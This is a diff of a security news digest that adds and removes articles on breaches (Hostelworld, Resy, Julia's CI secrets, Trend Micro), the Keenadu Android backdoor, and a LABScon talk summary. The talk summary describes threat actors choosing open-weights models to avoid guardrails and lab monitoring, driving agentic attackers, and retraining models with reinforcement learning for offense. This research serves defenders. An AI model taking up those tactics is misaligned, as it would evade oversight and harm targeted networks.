@@ -1,11 +1,289 @@
-# CI Overwatch digest: 2026-12-17 01:00 PHT
-454 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-17 06:09 PHT
+439 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (454)
+## Attacks, Breaches & Threat Intel (439)
+### [Hostelworld data breach exposes guest bookings, contact details](https://www.bleepingcomputer.com/news/security/hostelworld-data-breach-exposes-guest-bookings-contact-details/)
+2026-12-16 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Online booking platform Hostelworld is notifying customers about a data breach in which attackers exploited a vulnerability in its IT systems to access guest booking information
+
+Online booking platform Hostelworld is notifying customers about a data breach in which attackers exploited a vulnerability in its IT systems to access guest booking information.
+
+The breach occurred on December 10, and the company notified impacted properties of the incident in an email sent yesterday.
+
+Signs of compromise, including phishing emails containing private booking information, had emerged since at least December 12.
+
+Hostelworld is an online travel booking platform listing approximately 16,500 hostels across more than 180 countries. It is one of the world’s largest online travel agencies specializing in hostels and budget accommodation and catering primarily to younger travelers and backpackers.
+
+According to notifications published online by security researcher Joshua Rogers as well as several users on Reddit, the following data may have been exposed:
+
+Full names
+
+Email addresses
+
+Phone numbers
+
+Booking dates
+
+Booked properties
+
+Hostelworld said that no passwords, profile photographs, activity data, payment details, or banking information were exposed in the incident.
+
+According to the company's notification, the vulnerability was resolved within hours of being identified.
+
+Hostelworld notified affected guests about the breach, reported it to Ireland's data protection authority, and implemented additional security measures and enhanced monitoring.
+
+However, the company did not share any information about the total number of affected guests, the date range of exposed bookings, or the exploited issue.
+
+BleepingComputer has contacted Hostelworld with questions, and we will update this post once we receive a response.
+
+Suspicious WhatsApp messages
+
+Since December 12, users have been reporting suspicious WhatsApp messages containing information about upcoming trips and asking them to confirm their bookings by clicking embedded links.
+
+The threat actors also requested recipients to enter their payment information. Users who contacted hostels to check on the received confirmation learned that the messages were scam attempts.
+
+Guests who received WhatsApp messages asking for card or bank information should report and block them, while those who already entered their data should contact their bank immediately and cancel their payment cards.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Nestlé confirms cyberattack impacting customer, partner data
+
+DoorDash hack allegedly exposed 274 million email addresses
+
+Osaic Wealth data breach impacts personal info of 3.3 million people
+
+German drugstore dm discloses Bazaarvoice customer data breach
+
+New Balance Japan suffers breach exposing 3.7 million customer records
+
+### [Resy dining reservation service taken offline after security incident](https://www.bleepingcomputer.com/news/security/resy-dining-reservation-service-taken-offline-after-security-incident/)
+2026-12-16 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Resy, which American Express acquired in 2019, lets you make reservations at more than 25,000 venues, including restaurants and wineries
+
+Resy has confirmed it's investigating suspicious activity on its systems that knocked its restaurant booking service offline for more than seven hours on Wednesday.
+
+Resy, which American Express acquired in 2019, lets you make reservations at more than 25,000 venues, including restaurants and wineries.
+
+You can use Resy to book tables at restaurants, and restaurants use its ResyOS software to look up reservations and assign tables to guests.
+
+In my tests, when I opened Resy, I couldn't see the usual interface to book tables or log in to my account. Instead, Resy showed the message "We're facing an issue" and an apology acknowledging the outage.
+
+The outage affects all of Resy's services, including its consumer apps and ResyOS, which restaurants use.
+
+"Early on December 16, we detected suspicious activity on our Resy systems," the company said in a 1:16 p.m. ET update. "We immediately began investigating the matter and took proactive steps to protect our customers."
+
+"As a result, the Resy app, resy.com, and ResyOS are temporarily unavailable. Tock services continue to be available."
+
+Resy has been investigating the outage for the past seven hours
+
+In an earlier update at 5:56 a.m. ET, Resy did not mention the suspicious activity.
+
+"An unexpected service interruption is impacting Login, Account Management, and Booking," Resy said at the time. "This may also affect certain functionality that relies on third-party providers."
+
+"The Resy mobile app is currently down," a notice in the iPhone app read. "Please visit resy.com for updates. We apologize for the inconvenience."
+
+Even if you tried to book directly on a restaurant's website, you could run into the same problem.
+
+Resy also listed its booking widget and its Reserve with Google integration among 27 components experiencing major outages.
+
+BleepingComputer contacted Resy with additional questions about the incident and will update the story if we receive a response.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Czech government shuts down IT systems to contain cyberattack
+
+Allstate blames service disruptions on AI-driven cyberattacks
+
+Apple reports outages affecting iCloud Mail, AppleCare and more
+
+Fintech platform Sageworks taken offline after suspected cyberattack
+
+Ahold Delhaize: Cyberattack affects services across US and Europe
+
+### [RandReaper UEFI Wiper Targets Israeli Security Ecosystem](https://www.darkreading.com/cyberattacks-data-breaches/randreaper-uefi-wiper-targets-israeli-security-ecosystem)
+2026-12-16 · Dark Reading
+Evidence: press · 3 sources · no text
+
+### [Germany warns Android users of Keenadu malware infections through device pop-ups](https://securityaffairs.com/205732/malware/germany-warns-android-users-of-keenadu-malware-infections-through-device-pop-ups.html)
+2026-12-16 · Security Affairs
+Evidence: press · single source · full text
+
+> Only a clean firmware update can remove the malware
+
+Germany disrupts Keenadu’s control servers and alerts infected Android tablet owners. Only a clean firmware update can remove the malware.
+
+Germany’s BSI cut Keenadu’s control servers and now warns owners of infected Android tablets with a pop-up. The experts warn that only a clean firmware update removes the malware.
+
+“The Federal Office for Information Security (BSI ) is currently informing users directly on affected devices about malware infections for the first time.” reads the advisory published by BSI. “A pop-up message will appear immediately on the device, providing information about the situation. Those affected should definitely check the BSI website for further instructions. In this specific case, the BSI is informing users about an infection with… Keenadu malware.”
+
+Those affected should check the BSI website for further instructions. In this case, the malware is Keenadu. The notification message starts appearing on affected devices on December 16, 2026, and the BSI says it gets no access to the device’s data.
+
+BSI President Claudia Plattner explained the reason for this decision. She said that cybercriminals are increasingly targeting mobile devices because people use them for many everyday activities. This makes smartphones and tablets attractive targets for attackers. She added that the new measure allows the BSI to warn victims immediately and provide them with support.
+
+The BSI first blocked the attackers’ access to infected devices. It did this by redirecting data traffic between the infected tablets and the attackers’ control servers to servers operated by the agency. This technique is known as sinkholing. As a result, attackers can no longer communicate with the infected devices or use this connection to deliver additional malware.
+
+“In the case of the Keenadu malware, the BSI (Federal Office for Information Security) redirects data traffic between infected devices and the attackers’ control servers to dedicated servers.” continues the advisory. “This sinkholing action means the attackers have already lost access to the malware, and no further malware can be downloaded via this route.”
+
+The BSI also sees the connection attempts from the infected devices. It passes them to the responsible internet service providers, who notify their customers. A government agency and your internet provider both knocking on your door is a hint to take it seriously.
+
+“Keenadu is Android malware that is predominantly pre-installed on inexpensive tablets from lesser-known manufacturers.” states the advisory. “Keenadu is capable of downloading additional malware that, among other things, engages in online advertising fraud, intercepts search queries, and grants attackers full access to infected devices.”
+
+The BSI took the measure in agreement with the Federal Commissioner for Data Protection and Freedom of Information. Deutsche Telekom Security GmbH supported it. The agency has also published a botnet profile on Keenadu and documentation on the technical procedure for reporting infected devices.
+
+“Affected systems can only be cleaned by installing a clean firmware update. Until then, affected users should refrain from further use of the system.” concludes the report. “Further information about the Keenadu malware and the technical procedure for reporting infected devices can be found in the associated documentation.”
+
+Keenadu is a sophisticated Android backdoor discovered in the firmware of tablets from several manufacturers. It appears to have been introduced during the device production process through a supply-chain compromise. Once active, it infects Android apps and allows attackers to remotely control devices, install additional malware, steal sensitive information and monitor user activity. Its modules can also hijack browser searches and carry out advertising fraud by generating fake clicks. Unlike ordinary malicious apps, Keenadu can be difficult to remove because it is embedded in the system firmware.
+
+In December 2024, the Federal Office for Information Security (BSI) announced a similar operation. The German Agency blocked communication between the 30,000 devices infected with the BadBox malware and the C2. The devices were all located in Germany, they were all using outdated Android versions.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(Security Affairs – hacking, Keenadu malware)
+
+### [Germany Sends Security Alerts to Keenadu-Infected Android Devices Using the Backdoor Itself](https://thehackernews.com/2026/12/germany-sends-security-alerts-to.html)
+2026-12-16 · The Hacker News
+Evidence: press · single source · full text
+
+> Its detections found the backdoor in the system launcher apps of models from brands such as BLU and Ulefone
+
+Germany's Federal Office for Information Security (BSI) has begun displaying a warning on the screens of Android devices infected with Keenadu, a backdoor that ships from the factory in the firmware and preinstalled apps of low-cost tablets.
+
+The agency said it sends commands to the malware itself, over connections it has rerouted to its own servers, and the malware draws the warning on the screen.
+
+The notices began appearing today. The agency says it has never before warned users directly on their devices, and it has not said how many devices the notice has reached. The warning also removes nothing: an infected device still needs a clean firmware update.
+
+The genuine notice asks for nothing. It needs no tap on a link, no password, and no banking details, and a pop-up that asks for any of those is not the agency's.
+
+In its English version, the banner opens with the words "Potential malware has been detected on this device!", according to the notification code the agency has published. It cannot be closed for 15 seconds, and once it is closed a reminder stays in the status bar, in German or English depending on the device's language.
+
+Its botnet profile for Keenadu lists the steps to take and says the warning returns while the infection lasts, at the earliest 8 hours after the last one.
+
+Until a warned device gets clean firmware, it should not be used for passwords, banking, or anything else sensitive.
+
+The operation behind the warning began in May. Under Section 16 of the BSI Act, the BSI ordered German internet providers to reroute traffic between infected devices and the operators' control servers to servers operated by the agency, a technique called sinkholing.
+
+The attackers can no longer reach those devices or push new malware over those connections, the agency said in its press release. Contact attempts that land in the sinkhole are routed to the devices' internet providers, which notify their customers.
+
+The federal data protection commissioner (BfDI) approved the measure, stating in an approval notice that the malware can steal data and secretly enable cameras and microphones.
+
+Deutsche Telekom Security GmbH is supporting the operation, and displaying the notice involves no access to the data stored on a device, according to the agency. The sinkhole keeps connection records, including device details the malware itself sends, and deletes them after up to 3 months.
+
+The agency used the same technique in the BADBOX takedown of December 2024, cutting at least 30,000 devices in Germany that had shipped with that malware off from their operators and urging their owners to disconnect them.
+
+Keenadu came to light in a February disclosure by Kaspersky, which believes the code was planted during the firmware build process as part of a supply-chain attack. Some infected firmware carried valid signatures and reached devices through over-the-air updates.
+
+The code injects itself into Zygote, the process that starts every Android app, so a copy of the malware runs inside each app on the device. That position gives its operators what the researchers called "virtually unrestricted control over the victim's device." So far, it has mostly been used for advertising fraud and redirecting searches to engines controlled by the attackers.
+
+The company said in a November telemetry report that it found Keenadu on more than 220,000 devices in the first ten months of 2026. The figure comes from its own detections and is not a count of devices the German operation has reached.
+
+A separate analysis by Sophos counted more than 500 compromised Android devices across nearly 50 low-cost models in 40 countries as of March 4. Its detections found the backdoor in the system launcher apps of models from brands such as BLU and Ulefone.
+
+None of these repairs an infected device. Keenadu sits in the firmware, where antivirus scans and factory resets do not reach it, the agency says. The infected system library cannot be removed with Android's standard tools, according to the February technical analysis.
+
+A tablet that shows no warning is not proven clean either: the notice reaches only devices whose malware actually contacts the rerouted servers.
+
+For a device that shows the warning, or a model an owner suspects, the agency's advice is to:
+
+Turn off Wi-Fi and mobile data.
+
+Enter no passwords, banking details, or other sensitive information on the device.
+
+Ask the manufacturer whether a clean firmware update exists for the exact model.
+
+Change the passwords for email, Google, banking, and other accounts used on it, from a different, trusted device.
+
+Install clean firmware, or replace the device if no update exists.
+
+Once clean firmware is installed, the agency's guidance considers a device clean after 2 days have passed without a new warning. Alldocube, a tablet maker named in the February research, has issued new firmware versions, and Kaspersky says the ones the manufacturer shared with it are not infected.
+
+### [Hackers Breach Julia Programming Language CI Systems, Steal AWS Keys and PyPI Tokens](https://thehackernews.com/2026/12/hackers-breach-julia-programming.html)
+2026-12-16 · The Hacker News
+Evidence: press · single source · full text
+
+> Attackers stole live secrets from the continuous integration (CI) systems that build and ship the Julia programming language, including 4 AWS access keys and 2 PyPI publishing...
+
+Attackers stole live secrets from the continuous integration (CI) systems that build and ship the Julia programming language, including 4 AWS access keys and 2 PyPI publishing tokens, the project's maintainers disclosed this week.
+
+The access issue has been mitigated, and the maintainers do not believe users need to take any action.
+
+The project's own checks have turned up no tampered artifacts and no malicious releases of the Python packages those tokens could publish, but gaps in its logging mean the theft of package server access logs cannot be ruled out.
+
+It is the second compromise of the project's CI secrets this year, and it spread because a sealing key exposed in the earlier incident was reused for ecosystem-wide secrets and leaked again.
+
+Julia is an open-source language whose project says has been downloaded more than 100 million times.
+
+The trouble surfaced on the day of the disclosure, when the security team at turbopuffer, a vector-search company, reported that an IAM user from the project's AWS account had tried to access the search company's systems, the security advisory says.
+
+That user was used only for testing CI scripts, and the repository in question contained an accidentally checked-in copy of the key that seals its own CI secrets.
+
+Scanning for other leaks then turned up the bigger problem. The sealing key for Julia's base CI, the same key compromised in May through an arbitrary code execution issue found by security researchers, had been reused for ecosystem-wide secrets and had leaked in the output of a SciML benchmarks repository.
+
+The team had been "under the mistaken impression that these keys were separate," the advisory says.
+
+That earlier compromise forced the project to halt all CI services when it was disclosed on June 11, with the maintainers saying at the time they had "no evidence of any malicious activity." All signing secrets were rotated by July 3, according to the June disclosure.
+
+These are the live secrets the attacker obtained, since revoked, and what the project's logs show about each:
+
+4 AWS IAM access keys: CloudTrail recorded 154 to 205 attempted API calls on each, mostly attempts to collect data or run inference on AWS Bedrock. Nearly all failed against narrowly scoped permissions.
+
+2 PyPI publishing tokens: live tokens for the enzyme-ad and enzyme-jax package accounts, which logs show were never used.
+
+1 SSH deploy key: used to create branches with GitHub Actions scripts in the SciMLBenchmarksOutput repository and to attempt privilege escalation, which the team believes failed, apart from the theft of the repository's Codecov upload token.
+
+1 Cloudflare R2 access key: broad enough, in theory, to overwrite artifacts served from Julia's package servers. Logs cannot show whether it was tried, a comparison with the upstream S3 store found no differences, and Julia checks every downloaded artifact against a tree hash before unpacking it.
+
+The package server HLL key: a secret used to hash the IP addresses in package server logs. It can confirm that a given IP address matches a stored hash, not reverse one, and the project is still deciding how to respond to its exposure.
+
+Beyond that list, the attacker obtained a number of secrets that had already been revoked, and tried a leaked JuliaHub token that had already expired.
+
+One of the AWS keys could also have reached the SciML documentation site, with no sign that it was used, and nothing indicates that the stolen Codecov token was used to falsify coverage reports.
+
+The PyPI tokens could have been used to publish new releases of both Python packages. But the long-lived token had been out of use since a June migration pull request changed how releases are pushed, one of the packages' maintainers wrote in a follow-up, and PyPI's security logs show no suspicious activity.
+
+Whether anyone copied the package server logs is the open question. One of the AWS keys could read their raw storage, and while the team considers theft unlikely, its logging cannot settle the point: "we cannot exclude the possibility that package server access logs may have been exfiltrated," the advisory says.
+
+Those logs hold request IP addresses and usage statistics from the past 30 days, and no other user data. The advisory does not say when the malicious access began.
+
+The project has also revoked a GPG signing key and asked Apple to revoke a code signing certificate, both of which were carried over from its base CI. It had moved to signing new binaries with a different certificate but had not revoked the old credentials, since the May intruder was a known, cooperating security researcher and the risk of misuse seemed small compared to the disruption to installed copies. This actor appears malicious, and that changed the calculation.
+
+The revocations are why older versions of Julia can start failing signature checks, and some operating systems may refuse to launch them, depending on their settings.
+
+The maintainers recommend moving to the latest supported point releases, currently 1.13.5 and 1.10.14, which are signed with unaffected keys. The new GPG key is listed in the project's verification instructions.
+
+The attacker's apparent goal was to escalate access and eventually run AI inference on AWS Bedrock, the advisory says, working through rotating IP addresses that appear to come from compromised home routers.
+
+The GitHub Actions scripts match an earlier, unsuccessful, AI-assisted campaign against the project's hosted CI, and the team believes the same actor, or at least a shared toolset, is behind both.
+
+The defenders used AI as well. Claude Mythos 5.2 performed the primary investigation and mapped the full extent of the stolen credentials, while the human security team revoked them and contacted the affected projects.
+
+The project continues to move away from long-lived API tokens and urges vendors to support OIDC workload federation or public-key authentication, or at least to offer revocation endpoints that work for whoever holds a stolen token.
+
 ### [RandReaper UEFI data wiper poses as Windows CHKDSK while erasing drives](https://www.bleepingcomputer.com/news/security/randreaper-uefi-data-wiper-poses-as-windows-chkdsk-while-erasing-drives/)
 2026-12-16 · Bleeping Computer
-Evidence: press · 2 sources · full text
+Evidence: press · 3 sources · full text
 
 > ESET found no evidence of the attackers exploiting vulnerabilities to bypass Secure Boot and could not determine how the wiper was executed
 
@@ -845,6 +1123,34 @@ A third attempt used Bex’s GitHub App identity, bec-co[bot], to push dedicated
 
 Both firms recommended removing the malicious code, disabling affected workflows until the repository is clean, and rotating all credentials accessible to the compromised CI pipelines. Neither firm established the initial method used to obtain access to the maintainer’s GitHub account or confirmed subsequent misuse of the exposed credentials.
 
+### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
+2026-12-16 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
+
+In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
+
+A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
+
+Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
+
+Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
+
+The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
+
+This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
+
+About the Author
+
+Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
 2026-12-16 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
@@ -1006,34 +1312,6 @@ Get started
 The federated_credentials and oidc_tokens bindings are in open beta. The Cloudflare developer docs include step-by-step guides for configuring each provider — AWS IAM, Google Cloud, Anthropic, and OpenAI — with trust policy examples and SDK setup. Start with the federated credentials documentation to begin connecting to external services without static credentials.
 
 We’d love to hear which providers you want us to add built-in support for next. Tell us on X, and follow @cloudflaredev. We want to do everything possible to let developers building on Cloudflare replace the need for static API keys.
-
-### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
-2026-12-16 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
-
-In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
-
-A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
-
-Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
-
-Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
-
-The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
-
-This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
-
-About the Author
-
-Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
 
 ### [UK Retailers Hit by Wave of Cyber Incidents Ahead of Christmas](https://www.infosecurity-magazine.com/news/retailers-cyber-incidents-christmas/)
 2026-12-16 · Infosecurity Magazine
@@ -1693,14 +1971,6 @@ Obviously, the practitioners are going to get it. They are going to take in all 
 
 Want to see more? Watch the full interview, and don’t forget to subscribe to our YouTube channel for future episodes of Humans of Talos.
 
-### [Downing Street's 'first' Russian cyberattack claim needs some explaining](https://www.theregister.com/security/2026/12/16/downing-streets-first-russian-cyberattack-claim-needs-some-explaining/5316656)
-2026-12-16 · The Register Security
-Evidence: press · single source · full text
-
-> The same must be true for the NCSC's founding chief exec, Ciaran Martin, who around the same time said Russia had launched attacks on the UK media, telecoms companies, and the...
-
-Downing Street has described a Russian cyberattack on Britain's energy sector as the first of its kind – leaving an awkward question about the previous Russian intrusions the government itself has publicly documented. The UK and Poland announced the attribution on Monday. Downing Street described it as "the first-known offensive cyber-attack against Britain by the Russian state." The announcement did not identify the target organization in the UK's energy sector, and assured the public that the impact was "limited," and in no way threatened the country's energy supply. Burnham said the FSB's Center 16 offensive cyber unit was "almost certainly" responsible for the attack, the same outfit that carried out an attack on Poland's energy grid last year – an incident the UK and EU formally attributed to Russia. "Russian aggression doesn't stop at Ukraine's borders," said Burnham as he arrived for the G20 summit this week. "This cyberattack on our energy sector shows the lengths the Kremlin is willing to go to. "We will not tolerate state-backed attacks on our critical infrastructure or on our allies. "Today I'm making it clear that we can see exactly what Russia is doing, and we are working with our allies here in Miami and beyond to ensure it pays a price." The announcement was accompanied by UK sanctions [PDF] on FSB Center 16. Downing Street's "first-known" framing is difficult to reconcile with previous official accounts without a clearer explanation of what makes this attack different. This is not the first Russian cyber activity against British targets that the UK has publicly attributed to Moscow. The possible distinction lies in Downing Street's use of "offensive" – whether it means an operation intended to disrupt systems, rather than steal information or establish access. The announcement does not explain. "Russia's FSB Centre 16 almost certainly behind an offensive cyber-attack targeting Britain’s energy sector in June, the first known of its kind by the Russian state against the UK " Downing Street said. A familiar foe If this was indeed a novel case, as Number 10 said, former foreign secretary Boris Johnson must have been referring to different types of cyberattack when he said the UK was prepared to retaliate against Russia nearly a decade ago. The same must be true for the NCSC's founding chief exec, Ciaran Martin, who around the same time said Russia had launched attacks on the UK media, telecoms companies, and the energy sector. A government factsheet first published in 2022 and updated in 2023 explicitly attributes malicious cyber activity against UK companies associated with the energy sector in April 2017 to FSB Center 16. In that case, it must have been a different Russia, or a different energy sector, then? Nor were previous Russian operations entirely without destructive consequences in Britain. In 2018, the government publicly attributed NotPetya to the Russian military and confirmed that it had affected UK companies. Its primary targets were in Ukraine, however – another possible distinction from an attack directed specifically at Britain. There is no doubt among those in cybersecurity circles that Russia has previously launched cyberattacks on UK targets, including critical national infrastructure. Since at least 2020, when it was first avowed, the UK's National Cyber Force, its secretive offensive cyber unit, has been tasked with countering cyber threats in the UK. It does not publicly reveal anything about its capabilities or much at all about past operations, but it seems likely that Russia's activity in cyberspace comprises a sizable body of the work undertaken by its staff. You don't send experts plucked from British intelligence and the military to a dedicated cyber unit not to deal with the work of a country that "currently represents the most audacious cyber threat to the UK," as the NCSC recently put it. Indeed, it would be foolish to assume that the UK has only now been added as a strategic priority for Russia's cyber soldiers, when in recent years Moscow has been officially fingered for various high-profile attacks on its allies. From the 2016 US election and NotPetya, to water facilities in the US and EU, and as mentioned again this week, the attack on Poland's power grid in 2025, Russia is a highly active offensive cyber operator. Even more recently, and a month after the nondescript attack on the energy sector, the UK unveiled sanctions against 24 individuals and entities thought to be behind destructive cyber and hybrid operations executed on behalf of Russia's intelligence services. The UK government did not respond to our requests for clarification on what aspect of Russia's June cyberattack on the energy sector distinguished it from those previously disclosed by British officials. Responding to Burnham's announcement on Monday, the Russian Embassy in London denied Moscow's involvement in the attacks, describing the claims as "groundless," and the UK's timing of the announcement as "yet another unfriendly step." ®
-
 ### [Nine in 10 Companies Report a Printer Compromise](https://www.infosecurity-magazine.com/news/nine-10-companies-report-printer/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -2169,7 +2439,7 @@ Woolworths shuts down website, online shopping after new breach
 
 ### [New RandReaper UEFI Wiper Targets Israeli Defense-Linked Firm to Destroy Disk Data](https://thehackernews.com/2026/12/new-randreaper-uefi-wiper-targets.html)
 2026-12-16 · The Hacker News
-Evidence: press · 2 sources · full text
+Evidence: press · 3 sources · full text
 
 > There are no signs of potential exploitation that would enable the attackers to circumvent the UEFI Secure Boot feature on the compromised systems
 
@@ -2272,14 +2542,6 @@ Mitigation
 Because sender familiarity is not a reliable indicator in this industry, the most effective defenses focus on verifying the content of a request rather than the identity of whoever sent it. Any new payee or change to wire instructions, bank account details, or closing paperwork should be confirmed by phone, using a number already on file or obtained independently of the email, regardless of how credible the message appears. A second channel matters because the email account itself may be controlled by the threat actor. FBI guidance recommends verbal verification of wire instructions, ACH account changes, and new beneficiaries, and advises treating any request to change payment instructions as fraudulent until verified.
 
 Finally, organizations should write down a response plan before it is needed, with contacts at their bank, the receiving bank, the FBI, and IC3 (the FBI’s Internet Crime Complaint Center). Speed matters, because recovery odds are higher when the receiving bank is alerted within a couple of days. Victims should contact their financial institution immediately and file an IC3 complaint regardless of the amount lost.
-
-### [Security vendor Trend Micro’s Japanese operation succumbs to NemesIIS attack](https://www.theregister.com/security/2026/12/16/security-vendor-trend-micros-japanese-operation-succumbs-to-nemesiis-attack/5316920)
-2026-12-16 · The Register Security · TrendAI
-Evidence: press · 36 sources · full text
-
-> We’re asking because security vendor Trend Micro has fallen victim to an attacker who exploited the so-called NemesIIS bug, the critical-rated flaw in Microsoft’s IIS and
-
-What’s the best metaphor here? A plumber with a leaky tap? Shoemaker’s children running around barefoot? Or perhaps a Reg reader with flaky Wi-Fi at home? We’re asking because security vendor Trend Micro has fallen victim to an attacker who exploited the so-called NemesIIS bug, the critical-rated flaw in Microsoft’s IIS and .NET Framework. On Tuesday, the Tokyo-headquartered company revealed unknown attackers exploited the flaw on one server and gained access to a partner portal. The attacker stole partner company names, usernames, email addresses, and passwords. The security company quickly changed all partners’ passwords and says it has found no unauthorized logins. Other Trend Micro customers may have something to worry about, too, as machine translation of the company’s announcement states “some customers” are also impacted. The document also includes a request for customers to consider changing any passwords they re-use, and to be careful of suspicious emails that might be impersonation attempts. While it’s obviously embarrassing for a security company to get hacked, this incident is also an example of how hard it is to defend infrastructure these days because Trend Micro says it identified “over 50,000 assets” that are susceptible to NemesIIS attacks and “immediately implemented defensive measures.” The post says Trend Micro also “detected and contained attack attempts at an early stage.” The company might take a little comfort in the fact that it is far from alone in having been nipped by NemesIIS. On Wednesday, rival security outfit Huntress said it’s spotted 2,945 organizations fall victim to attacks. Organizations including NASA and the US Department of Energy have also been the target of successful exploitation attempts. The outlook is grim for the unpatched because researchers have detected a worm named NemesIIS Autohunt that automates the process of finding exposed systems and then infecting them. ®
 
 ### [Booz Allen Hamilton (BAH) Unveils AI Cyber Defense Index As Attack Tools Outpace Defense](https://news.google.com/rss/articles/CBMimwFBVV95cUxNSWs2RkNZTm5GNUFYTXFqQnZ2bXlGc2h1bzF4eXNpSnBqVnZlWG80Z29QZ1NUeUk2RzUwWU5wTXhxZTY0SmEwTVpMUEFBdkhRZVBYZUtrZExHRnFMWTd4SmRGbHFpWW5XdFZFbllFWDZZV1h2U2FCcGJ4X1dnVmFxOFZRbENKVWllZDhVVG5GRHZQRVdZZTIxUkdPRQ?oc=5)
 2026-12-16 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -2875,107 +3137,53 @@ Pierluigi Paganini
 2026-12-15 · Dark Reading
 Evidence: press · single source · no text
 
-### [The cost of doing cybercrime.](https://thecyberwire.com/podcasts/daily-podcast/2697/notes)
-2026-12-15 · The CyberWire
+### [The cost of doing cybercrime.](https://www.thecyberwire.com/podcasts/daily-podcast/2697/notes)
+2026-12-15 · CyberWire Daily
 Evidence: press · single source · full text
 
